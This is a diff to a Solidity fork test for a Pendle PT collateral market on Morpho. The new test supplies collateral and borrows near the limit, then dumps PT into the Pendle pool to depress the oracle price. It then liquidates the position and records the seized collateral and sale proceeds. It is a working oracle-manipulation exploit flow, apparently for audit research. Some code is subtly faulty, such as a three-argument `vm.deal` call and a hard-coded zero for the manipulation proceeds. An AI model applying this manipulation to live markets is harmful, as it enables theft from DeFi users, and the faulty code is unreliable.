@@ -18,6 +18,7 @@ interface IERC20PT {
 }
 struct MarketParamsPT { address loanToken; address collateralToken; address oracle; address irm; uint256 lltv; }
 interface IMorphoActionsPT {
+    function liquidate(MarketParamsPT calldata params,address borrower,uint256 seizedAssets,uint256 repaidShares,bytes calldata data) external returns(uint256,uint256);
     function supplyCollateral(MarketParamsPT calldata params,uint256 assets,address onBehalf,bytes calldata data) external;
     function borrow(MarketParamsPT calldata params,uint256 assets,uint256 shares,address onBehalf,address receiver) external returns(uint256,uint256);
     function withdrawCollateral(MarketParamsPT calldata params,uint256 assets,address onBehalf,address receiver) external;
@@ -47,6 +48,7 @@ interface IPendleSwapCallbackPT {
     function swapCallback(int256 ptToAccount,int256 syToAccount,bytes calldata data) external;
 }
 interface IMorphoPT {
+    function position(bytes32 id,address user) external view returns(uint256,uint128,uint128);
     function idToMarketParams(bytes32 id) external view returns(address,address,address,address,uint256);
     function market(bytes32 id) external view returns(uint128,uint128,uint128,uint128,uint128,uint128);
 }
@@ -65,6 +67,7 @@ contract PTUSDatEconomicFork is IPendleSwapCallbackPT {
     bytes32 constant MARKET_ID = 0x093bd94086b08a013c96dc0776ebf663e9300e742a2c14479211cc35da6c3439;
 
     address internal syToken;
+    event LiquidationImpact(uint256 ptManipulation,uint256 syFromManipulation,uint256 debtRepaid,uint256 collateralSeized,uint256 syFromSeizedCollateral,uint256 collateralLeft,uint256 debtSharesLeft);
     event SpotImpact(uint256 ptIn,uint256 syOut,uint256 spotBefore,uint256 spotAfter,uint256 twapBefore,uint256 twapAfter,uint256 metaBefore,uint256 metaAfter);
 
     function setUp() public {
@@ -175,6 +178,55 @@ contract PTUSDatEconomicFork is IPendleSwapCallbackPT {
 
         vm.expectRevert();
         IMorphoActionsPT(MORPHO).withdrawCollateral(params,1,address(this),address(this));
+    }
+
+    function testManipulatedOracleEnablesThirdPartyLiquidationAndMeasuresSaleProceeds() public {
+        (address loan,address collateral,address oracle,address irm,uint256 lltv) =
+            IMorphoPT(MORPHO).idToMarketParams(MARKET_ID);
+        MarketParamsPT memory params = MarketParamsPT(loan,collateral,oracle,irm,lltv);
+
+        uint256 collateralAmount = 10_000 * 1e6;
+        uint256 ptForManipulation = 10_000 * 1e6;
+        _mintForkOnlyPT(collateralAmount + ptForManipulation);
+        require(IERC20PT(PT).approve(MORPHO,type(uint256).max),"PT approval failed");
+        IMorphoActionsPT(MORPHO).supplyCollateral(params,collateralAmount,address(this),"");
+
+        uint256 priceBefore = IMetaPT(META).price();
+        uint256 maxBorrow = (collateralAmount * priceBefore / 1e36) * lltv / 1e18;
+        uint256 borrowAmount = maxBorrow - 10_000;
+        IMorphoActionsPT(MORPHO).borrow(params,borrowAmount,0,address(this),address(this));
+
+        (uint256 spotBefore,,,,) = (IPendleOraclePT(PENDLE_ORACLE).getPtToAssetRate(MARKET,0),0,0,0,0);
+        IPendleMarketPT(MARKET).swapExactPtForSy(address(this),ptForManipulation,hex"01");
+        vm.warp(block.timestamp + 900);
+        uint256 priceAfter = IMetaPT(META).price();
+        require(priceAfter < priceBefore,"price did not fall");
+
+        (uint256 supplyShares,uint128 borrowShares,uint128 collateralBefore) =
+            IMorphoPT(MORPHO).position(MARKET_ID,address(this));
+        require(borrowShares > 0 && collateralBefore == collateralAmount,"borrower position mismatch");
+
+        uint256 debtToRepay = borrowAmount + 10_000; // cushion for share rounding/interest
+        vm.deal(loan,address(this),debtToRepay);
+        require(IERC20PT(loan).approve(MORPHO,type(uint256).max),"USDC approval failed");
+
+        (uint256 seized,uint256 repaid) =
+            IMorphoActionsPT(MORPHO).liquidate(params,address(this),0,borrowShares,"");
+        require(seized > 0 && repaid > 0,"liquidation returned zero");
+        (,,uint128 collateralLeft) = IMorphoPT(MORPHO).position(MARKET_ID,address(this));
+        (,uint128 debtSharesLeft,) = _position();
+        uint256 syFromSeized;
+        if (seized > 0) (syFromSeized,) = IPendleMarketPT(MARKET).swapExactPtForSy(address(this),seized,hex"01");
+
+        uint256 syFromManipulation = 0;
+        emit LiquidationImpact(ptForManipulation,syFromManipulation,repaid,seized,syFromSeized,collateralLeft,debtSharesLeft);
+        require(debtSharesLeft == 0,"debt shares remain after full-share liquidation");
+        require(collateralLeft + seized == collateralBefore,"collateral accounting mismatch");
+        require(spotBefore > 0 && supplyShares == 0,"unexpected test state");
+    }
+
+    function _position() internal view returns(uint256,uint128,uint128) {
+        return IMorphoPT(MORPHO).position(MARKET_ID,address(this));
     }
 
     function _mintForkOnlyPT(uint256 amount) internal {
